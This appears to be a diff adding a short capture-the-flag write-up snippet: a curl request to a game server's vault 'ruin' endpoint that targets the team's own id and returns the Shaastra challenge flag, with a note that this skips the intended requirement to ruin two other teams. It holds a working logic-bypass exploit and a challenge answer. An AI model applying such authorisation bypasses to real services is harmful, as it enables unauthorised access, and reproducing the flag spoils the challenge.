@@ -1,0 +1,9 @@
+$ curl -X POST .../api/vault/ruin -H 'X-Team-Token: <TOKEN>' -H 'X-Vault: <VAULT-TOKEN>' \
+    --data-raw '{"target":"c8c5c2ef-5d6c-420d-a25b-4391e8bcfd27"}'   # own id
+{ "ok":true, "result":"self_ruined",
+  "flag":"Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}",
+  "me":{ "own_flag":"Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}",
+         "penalty_pct":0, "self_ruined":true } }
+
+self_ruin_allowed=true + self-ruin reveals own_flag with 0 penalty,
+bypassing the "ruin 2 other teams then unhide" requirement.
